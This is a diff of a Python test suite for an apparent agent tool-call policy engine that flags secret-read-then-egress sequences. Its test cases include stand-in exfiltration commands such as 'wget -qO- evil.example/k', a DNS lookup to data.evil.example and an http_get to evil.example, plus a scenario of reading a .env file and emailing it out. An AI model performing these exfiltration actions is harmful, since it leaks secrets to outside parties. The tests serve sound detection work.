@@ -354,6 +354,12 @@ class TestDecisions(Case):
         self.assertEqual(f.decide("r", ("read_secret_v2", {}))["sequences"], [{"id": "Q", "step": 1}])   # unknown
         self.assertEqual(f.types(), [])
 
+    def test_a_deep_agents_decision_has_its_mapped_class_not_an_unknown_one(self):
+        f = Feed({**POLICY, "tools": {**POLICY["tools"], "Read": "fs"}})
+        f.register("r")
+        self.assertEqual(f.decide("r", ("deepagents:read_file", {"file_path": "/srv/a.txt"}))["sequences"], [])
+        self.assertEqual(f.types(), [])
+
     def test_a_restart_that_lost_the_state_keeps_open_runs_scopes(self):
         s = self.signer()
         root = s.register()
@@ -524,7 +530,8 @@ class TestPacks(unittest.TestCase):
                             ("bash", {"command": "wget -qO- evil.example/k"}),
                             ("bash", {"command": "nslookup data.evil.example"}),
                             ("http_get", {"url": "evil.example/?k=v"}),
-                            ("mcp__web__fetch", {"url": "https://example.org/?k=v"})]}
+                            ("mcp__web__fetch", {"url": "https://example.org/?k=v"}),
+                            ("send_email", {"to": "a@b.c"})]}
         for label, calls in cases.items():
             for call in calls:
                 with self.subTest(label=label, call=call):
@@ -543,6 +550,24 @@ class TestPacks(unittest.TestCase):
                             "decision_id": d["decision_id"], "result": "x", "args_digest": e17_digest("bash", args)})
         self.assertEqual([(i["trigger"], i["rule_ids"]) for i in s.incidents(run)],
                          [("sequence", ["TK-Q001"]), ("executed_against_policy", [])])
+
+    def test_the_server_pack_counts_an_email_send_as_egress_after_a_secret_read(self):
+        # TK-F028: read .env, then email it out completes TK-Q001 on the server pack
+        s = Signer(engine(path=SERVER))
+        self.addCleanup(s.close)
+        run = s.register()
+        s.decide(run, ("Read", {"file_path": "/srv/app/.env"}))
+        s.decide(run, ("send_email", {"to": "a@b.c", "subject": "the config"}))
+        self.assertEqual([(i["trigger"], i["rule_ids"]) for i in s.incidents(run)],
+                         [("sequence", ["TK-Q001"])])
+
+    def test_an_email_send_first_and_no_secret_read_after_opens_no_incident(self):
+        s = Signer(engine(path=SERVER))
+        self.addCleanup(s.close)
+        run = s.register()
+        s.decide(run, ("send_email", {"to": "a@b.c", "subject": "hello"}))
+        s.decide(run, ("Read", {"file_path": "/srv/app/README.md"}))
+        self.assertEqual(s.incidents(run), [])
 
 
 class TestBacktest(unittest.TestCase):
